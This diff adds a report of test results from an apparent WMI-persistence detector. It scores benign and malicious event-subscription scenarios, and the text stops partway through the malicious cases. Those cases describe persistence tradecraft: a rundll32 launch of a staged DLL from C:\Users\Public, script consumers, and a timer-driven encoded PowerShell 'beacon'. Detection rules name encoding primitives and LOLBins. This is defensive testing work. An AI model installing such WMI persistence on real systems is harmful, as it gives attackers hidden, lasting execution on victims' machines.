@@ -1,0 +1,935 @@
+==============================================================================
+scenario : DB01_builtin_scm_uppercase_query  (label=0)
+category : benign
+verdict  : BENIGN   score=0/100
+truth    : Built-in SCM Event Log subscription with uppercase WQL query; tests case-insensitive allowlist matching.
+------------------------------------------------------------------------------
+[    benign]   0  SCM Event Log Filter -> NTEventLogEventConsumer:SCM Event Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=SELECT * FROM MSFT_SCMEventLogEvent
+             +0   R00 Matched signed baseline allow-list :: Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.
+
+==============================================================================
+scenario : DB02_builtin_scm_duplicate_5861  (label=0)
+category : benign
+verdict  : BENIGN   score=0/100
+truth    : Built-in SCM Event Log subscription with 3 duplicate 5861 activation records across service restarts.
+------------------------------------------------------------------------------
+[    benign]   0  SCM Event Log Filter -> NTEventLogEventConsumer:SCM Event Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=select * from MSFT_SCMEventLogEvent
+             +0   R00 Matched signed baseline allow-list :: Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.
+
+==============================================================================
+scenario : DB03_builtin_scm_repo_only  (label=0)
+category : benign
+verdict  : BENIGN   score=0/100
+truth    : Built-in SCM Event Log subscription present in repository with missing 5861 log (log rollover).
+------------------------------------------------------------------------------
+[    benign]   0  SCM Event Log Filter -> NTEventLogEventConsumer:SCM Event Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=select * from MSFT_SCMEventLogEvent
+             +0   R00 Matched signed baseline allow-list :: Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.
+
+==============================================================================
+scenario : DB04_emulated_sccm_ccmeval  (label=0)
+category : benign
+verdict  : BENIGN   score=25/100
+truth    : Emulated (document-derived) SCCM client health evaluation running ccmeval.exe on a daily timer.
+------------------------------------------------------------------------------
+[    benign]  25  SMS Client Health Evaluation -> CommandLineEventConsumer:SMS Client Health Action
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'CCMClientEvalTimer'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+
+==============================================================================
+scenario : DB05_emulated_sccm_policy_ns  (label=0)
+category : benign
+verdict  : BENIGN   score=20/100
+truth    : Emulated (document-derived) ConfigMgr policy monitor stored in root\ccm\Policy using LogFileEventConsumer.
+------------------------------------------------------------------------------
+[    benign]  20  CCM Policy Agent Monitor -> LogFileEventConsumer:CCM Policy Agent Log
+             namespace=root\ccm\Policy  event_ns=root\ccm\Policy  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 300 WHERE TargetInstance ISA 'CCM_Policy'
+             +12  R11 Non-default WMI namespace :: filter/consumer stored in root\ccm\Policy; events consumed from root\ccm\Policy. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB06_emulated_defender_av_health  (label=0)
+category : benign
+verdict  : BENIGN   score=36/100
+truth    : Emulated (document-derived) Windows Defender AV status audit querying root\Microsoft\Windows\Defender.
+------------------------------------------------------------------------------
+[    benign]  36  Defender Signature Health Audit -> NTEventLogEventConsumer:Defender Health EventLog
+             namespace=root\subscription  event_ns=root\Microsoft\Windows\Defender  creator=S-1-5-19
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'MSFT_MpComputerStatus'
+             +15  R10 Name masquerades as a trusted component :: Subscription name contains 'Defender', a common masquerading pattern for T1546.003.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Defender Signature Health Audit' records user 'NT AUTHORITY\LOCAL SERVICE' rather than SYSTEM.
+             +6   R11 Non-default WMI namespace :: events consumed from root\Microsoft\Windows\Defender. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB07_emulated_av_quarantine_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=33/100
+truth    : Emulated (document-derived) AV service state audit logging to ProgramData\SecurityOps.
+------------------------------------------------------------------------------
+[    benign]  33  Endpoint AV Service Monitor -> LogFileEventConsumer:Endpoint AV Service Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 120 WHERE TargetInstance ISA 'Win32_Service'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB08_emulated_backup_wbadmin_cmd  (label=0)
+category : benign
+verdict  : BENIGN   score=25/100
+truth    : Emulated (document-derived) Windows Server Backup scheduled command via wbadmin.exe with benign WmiPrvSE telemetry.
+------------------------------------------------------------------------------
+[    benign]  25  Server Backup Timer -> CommandLineEventConsumer:Server Backup Runner
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'WbadminNightlyTimer'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+
+==============================================================================
+scenario : DB09_emulated_backup_vss_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=5/100
+truth    : Emulated (document-derived) Volume Shadow Copy backup completion audit via NTEventLogEventConsumer.
+------------------------------------------------------------------------------
+[    benign]   5  VSS Backup Completion Audit -> NTEventLogEventConsumer:VSS Backup EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_ShadowCopy'
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB10_emulated_scom_perf_monitor  (label=0)
+category : benign
+verdict  : BENIGN   score=20/100
+truth    : Emulated (document-derived) SCOM-style CPU threshold mailer under NETWORK SERVICE.
+------------------------------------------------------------------------------
+[    benign]  20  SCOM Processor Watermark -> SMTPEventConsumer:SCOM Processor Mailer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-20
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_Processor'
+             +10  R01 Permanent consumer registered :: SMTPEventConsumer is a permanent consumer and needs an explicit business justification.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'SCOM Processor Watermark' records user 'NT AUTHORITY\NETWORK SERVICE' rather than SYSTEM.
+
+==============================================================================
+scenario : DB11_emulated_scom_service_log  (label=0)
+category : benign
+verdict  : SUSPICIOUS   score=53/100
+truth    : Emulated (document-derived) monitoring service account (svc_monitoring) logging Win32_Service state.
+------------------------------------------------------------------------------
+[suspicious]  53  Ops Service Health Probe -> LogFileEventConsumer:Ops Service Health Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1105
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_Service'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1105 (NT230LAB\svc_monitoring) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Ops Service Health Probe' records user 'NT230LAB\svc_monitoring' rather than SYSTEM.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB12_emulated_inventory_wmi_ns  (label=0)
+category : benign
+verdict  : BENIGN   score=18/100
+truth    : Emulated (document-derived) NIC link-state monitor in root\WMI event namespace.
+------------------------------------------------------------------------------
+[    benign]  18  NIC Link State Monitor -> LogFileEventConsumer:NIC Link State Log
+             namespace=root\subscription  event_ns=root\WMI  creator=S-1-5-18
+             query=SELECT * FROM MSNdis_StatusMediaConnect
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB13_multi_consumer_dual_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=23/100
+truth    : Multi-consumer filter: one LogicalDisk filter bound to both LogFileEventConsumer and NTEventLogEventConsumer.
+------------------------------------------------------------------------------
+[    benign]  23  Disk Threshold Dual Audit -> LogFileEventConsumer:Disk Threshold Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+[    benign]  10  Disk Threshold Dual Audit -> NTEventLogEventConsumer:Disk Threshold EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+
+==============================================================================
+scenario : DB14_multi_chain_benign_pair  (label=0)
+category : benign
+verdict  : BENIGN   score=10/100
+truth    : Multi-chain bundle with two independent benign subscriptions (allowlisted SCM + capacity SMTP mailer).
+------------------------------------------------------------------------------
+[    benign]   0  SCM Event Log Filter -> NTEventLogEventConsumer:SCM Event Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=select * from MSFT_SCMEventLogEvent
+             +0   R00 Matched signed baseline allow-list :: Object matches known-good entry 'builtin-scm-eventlog'. Exact query, class and namespace were required for the match.
+[    benign]  10  Storage Capacity Mailer Filter -> SMTPEventConsumer:Storage Capacity Mailer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +10  R01 Permanent consumer registered :: SMTPEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB15_orphan_filter_decommissioned  (label=0)
+category : benign
+verdict  : BENIGN   score=20/100
+truth    : Leftover decommissioned benign LogicalDisk filter with no consumer or binding.
+------------------------------------------------------------------------------
+[    benign]  20  Legacy Disk Monitor Filter -> :
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-32-544 (BUILTIN\Administrators) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+
+==============================================================================
+scenario : DB16_orphan_consumer_decommissioned  (label=0)
+category : benign
+verdict  : BENIGN   score=28/100
+truth    : Leftover decommissioned benign LogFileEventConsumer with no filter or binding.
+------------------------------------------------------------------------------
+[    benign]  28   -> LogFileEventConsumer:Legacy Capacity Log Consumer
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB17_missing_binding_staged_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=15/100
+truth    : Staged benign filter and NTEventLogEventConsumer with missing __FilterToConsumerBinding.
+------------------------------------------------------------------------------
+[    benign]  10  Staged Volume Audit Filter -> :
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+[    benign]  15   -> NTEventLogEventConsumer:Staged Volume Audit EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=
+             +10  R12 Dangling filter/consumer without binding :: A permanent object exists without a __FilterToConsumerBinding. It may be a leftover or an attempt to hide the chain.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB18_dangling_binding_missing_consumer  (label=0)
+category : benign
+verdict  : BENIGN   score=4/100
+truth    : Dangling binding left after administrator deleted the target LogFileEventConsumer.
+------------------------------------------------------------------------------
+[    benign]   4  Print Queue Audit Filter -> :
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_PrintJob'
+             +4   R13 No 5861 activation record for repository object :: Subscription is present in the WMI repository but no corresponding WMI-Activity 5861 event was collected; verify logging coverage or log tampering.
+
+==============================================================================
+scenario : DB19_multi_consumer_ops_timer  (label=0)
+category : benign
+verdict  : BENIGN   score=30/100
+truth    : Multi-consumer benign timer triggering both LogFileEventConsumer and gpupdate.exe.
+------------------------------------------------------------------------------
+[    benign]  23  Scheduled Policy Refresh Filter -> LogFileEventConsumer:Scheduled Policy Refresh Log
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'PolicyRefreshDualTimer'
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+[    benign]  30  Scheduled Policy Refresh Filter -> CommandLineEventConsumer:Scheduled Policy Refresh Cmd
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'PolicyRefreshDualTimer'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+
+==============================================================================
+scenario : DB20_event_only_fallback_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=5/100
+truth    : Event-only fallback: repository lists are empty while 5861 captures benign disk audit activation.
+------------------------------------------------------------------------------
+[    benign]   5  Disk Space Event Audit -> NTEventLogEventConsumer:Disk Space EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB21_repo_only_missing_5861_audit  (label=0)
+category : benign
+verdict  : BENIGN   score=37/100
+truth    : Repo-only benign inventory subscription where WMI-Activity 5861 was cleared or not retained.
+------------------------------------------------------------------------------
+[    benign]  37  Hardware Spec Audit -> LogFileEventConsumer:Hardware Spec Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_ComputerSystem'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+             +4   R13 No 5861 activation record for repository object :: Subscription is present in the WMI repository but no corresponding WMI-Activity 5861 event was collected; verify logging coverage or log tampering.
+
+==============================================================================
+scenario : DB22_query_lowercase_multiline  (label=0)
+category : benign
+verdict  : BENIGN   score=5/100
+truth    : Benign audit using lowercase, multiline tabs, extra spaces, and double-quoted WQL literals.
+------------------------------------------------------------------------------
+[    benign]   5  Volume Free Space Check -> NTEventLogEventConsumer:Volume Free Space EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=select  *
+	from  __instancemodificationevent
+	within   900
+	where  (targetinstance  isa  "win32_logicaldisk")
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB23_query_group_within  (label=0)
+category : benign
+verdict  : BENIGN   score=18/100
+truth    : Benign print-spooler aggregation using WQL GROUP WITHIN 600 clause.
+------------------------------------------------------------------------------
+[    benign]  18  Print Job Summary -> LogFileEventConsumer:Print Job Summary Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_PrintJob' GROUP WITHIN 600
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB24_process_telemetry_benign_child  (label=0)
+category : benign
+verdict  : BENIGN   score=25/100
+truth    : Benign robocopy backup with WmiPrvSE.exe spawning robocopy.exe; R14 must ignore benign child process.
+------------------------------------------------------------------------------
+[    benign]  25  Archive Sync Timer -> CommandLineEventConsumer:Archive Sync Action
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-18
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'ArchiveSyncTimer'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+
+==============================================================================
+scenario : DB25_process_telemetry_unrelated_noise  (label=0)
+category : benign
+verdict  : BENIGN   score=18/100
+truth    : Benign subscription paired with unrelated explorer.exe -> cmd.exe background process noise in process_events.jsonl.
+------------------------------------------------------------------------------
+[    benign]  18  Timezone Drift Audit -> LogFileEventConsumer:Timezone Drift Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_TimeZone'
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB26_principal_local_service  (label=0)
+category : benign
+verdict  : BENIGN   score=15/100
+truth    : Benign audit created under NT AUTHORITY\LOCAL SERVICE (S-1-5-19) watching Win32_TimeZone.
+------------------------------------------------------------------------------
+[    benign]  15  Time Configuration Audit -> NTEventLogEventConsumer:Time Configuration EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-19
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_TimeZone'
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Time Configuration Audit' records user 'NT AUTHORITY\LOCAL SERVICE' rather than SYSTEM.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB27_principal_network_service  (label=0)
+category : benign
+verdict  : BENIGN   score=28/100
+truth    : Benign network configuration logger created under NT AUTHORITY\NETWORK SERVICE (S-1-5-20).
+------------------------------------------------------------------------------
+[    benign]  28  NIC Configuration Audit -> LogFileEventConsumer:NIC Configuration Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-20
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA 'Win32_NetworkAdapterConfiguration'
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +10  R13 Activation logged under a user account :: Event 5861 for 'NIC Configuration Audit' records user 'NT AUTHORITY\NETWORK SERVICE' rather than SYSTEM.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB28_principal_admins_wql_service  (label=0)
+category : benign
+verdict  : BENIGN   score=30/100
+truth    : Benign service audit registered by BUILTIN\Administrators (S-1-5-32-544) and activated under SYSTEM.
+------------------------------------------------------------------------------
+[    benign]  30  Admin Service Audit -> NTEventLogEventConsumer:Admin Service EventLog
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-32-544
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 120 WHERE TargetInstance ISA 'Win32_Service'
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-32-544 (BUILTIN\Administrators) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB29_principal_helpdesk_logfile  (label=0)
+category : benign
+verdict  : BENIGN   score=38/100
+truth    : Benign disk audit created by NT230LAB\helpdesk logging to ProgramData; exercises R05+R09+R13 false-positive boundary.
+------------------------------------------------------------------------------
+[    benign]  38  Helpdesk Disk Probe -> LogFileEventConsumer:Helpdesk Disk Log
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1002
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_LogicalDisk'
+             +10  R05 User-writable target path :: Action references \ProgramData\, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1002 (NT230LAB\helpdesk) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Helpdesk Disk Probe' records user 'NT230LAB\helpdesk' rather than SYSTEM.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DB30_custom_ns_standardcimv2  (label=0)
+category : benign
+verdict  : BENIGN   score=11/100
+truth    : Benign network adapter audit querying root\StandardCimv2 with duplicate 5861 records.
+------------------------------------------------------------------------------
+[    benign]  11  StandardCimv2 NetAdapter Audit -> NTEventLogEventConsumer:NetAdapter EventLog
+             namespace=root\subscription  event_ns=root\StandardCimv2  creator=S-1-5-18
+             query=SELECT * FROM __InstanceModificationEvent WITHIN 300 WHERE TargetInstance ISA 'MSFT_NetAdapter'
+             +6   R11 Non-default WMI namespace :: events consumed from root\StandardCimv2. Custom namespaces hide subscriptions from the usual root\subscription triage.
+             +5   R01 Permanent consumer registered :: NTEventLogEventConsumer is a permanent consumer and needs an explicit business justification.
+
+==============================================================================
+scenario : DM01_multi_consumer_dual_exec  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+truth    : Multi-consumer filter: one process-creation filter bound to both CommandLineEventConsumer and ActiveScriptEventConsumer.
+------------------------------------------------------------------------------
+[ malicious] 100  Dual Stage Loader Filter -> CommandLineEventConsumer:Dual Stage Rundll32
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'notepad.exe'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +20  R14 WmiPrvSE spawned a suspicious child process :: Consumer execution produced: rundll32.exe C:\Users\Public\stage1.dll,Entry
+             +15  R04 Command interpreter or LOLBin launch :: Action starts rundll32.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references \Users\Public\, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Dual Stage Loader Filter' records user 'NT230LAB\student' rather than SYSTEM.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+[ malicious] 100  Dual Stage Loader Filter -> ActiveScriptEventConsumer:Dual Stage VBScript
+             namespace=root\subscription  event_ns=root\cimv2  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'notepad.exe'
+             +25  R01 High-risk permanent consumer class :: ActiveScriptEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +20  R14 WmiPrvSE spawned a suspicious child process :: Consumer execution produced: rundll32.exe C:\Users\Public\stage1.dll,Entry
+             +15  R06 Scripting host abuse in inline script :: Inline script uses Scripting.FileSystemObject to create processes or write files, the usual ActiveScriptEventConsumer payload.
+             +15  R07 WQL watches a security-sensitive class :: Filter subscribes to instance create/modify/delete events on a process, service, logon, registry or SCM class.
+             +10  R05 User-writable target path :: Action references \Users\Public\, a location writable by non-privileged users (staging/marker location).
+             +10  R08 High-frequency WQL polling :: WITHIN 5s causes very high-frequency polling.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Dual Stage Loader Filter' records user 'NT230LAB\student' rather than SYSTEM.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+
+==============================================================================
+scenario : DM02_multi_consumer_cmd_plus_log  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
+truth    : Multi-consumer filter combining encoded PowerShell CommandLineEventConsumer with %TEMP% LogFileEventConsumer.
+------------------------------------------------------------------------------
+[ malicious] [BLOCKED] 100  Timer Dual Beacon Filter -> CommandLineEventConsumer:Timer Dual Encoded Cmd
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'DualBeaconTimer'
+             +25  R01 High-risk permanent consumer class :: CommandLineEventConsumer executes an action automatically when the filter fires; it is the preferred T1546.003 consumer type.
+             +25  R02 Encoded or obfuscated action :: Consumer action contains an encoding/obfuscation primitive (-EncodedCommand, FromBase64String, [char[]] ...).
+             +15  R04 Command interpreter or LOLBin launch :: Action starts powershell.exe, which is typical for scripted execution but uncommon for monitoring consumers.
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Timer Dual Beacon Filter' records user 'NT230LAB\student' rather than SYSTEM.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+[suspicious]  43  Timer Dual Beacon Filter -> LogFileEventConsumer:Timer Dual Beacon Log
+             namespace=root\subscription  event_ns=root\default  creator=S-1-5-21-1004336348-1177238915-682003330-1001
+             query=SELECT * FROM __TimerEvent WHERE TimerID = 'DualBeaconTimer'
+             +10  R05 User-writable target path :: Action references %TEMP%, a location writable by non-privileged users (staging/marker location).
+             +10  R09 Subscription created by a non-SYSTEM principal :: CreatorSID S-1-5-21-1004336348-1177238915-682003330-1001 (NT230LAB\student) is not LOCAL SYSTEM; WMI persistence is normally installed by an interactive user or attacker context.
+             +10  R13 Activation logged under a user account :: Event 5861 for 'Timer Dual Beacon Filter' records user 'NT230LAB\student' rather than SYSTEM.
+             +8   R01 Permanent consumer registered :: LogFileEventConsumer is a permanent consumer and needs an explicit business justification.
+             +5   R12 Filter bound to multiple consumers :: Several consumers share one filter; legitimate deployments usually have a 1:1 binding.
+
+==============================================================================
+scenario : DM03_multi_chain_mixed_bundle  (label=1)
+category : malicious
+verdict  : MALICIOUS   score=100/100
+policy   : CRITICAL OVERRIDE (blocked=true, score forced to 100)
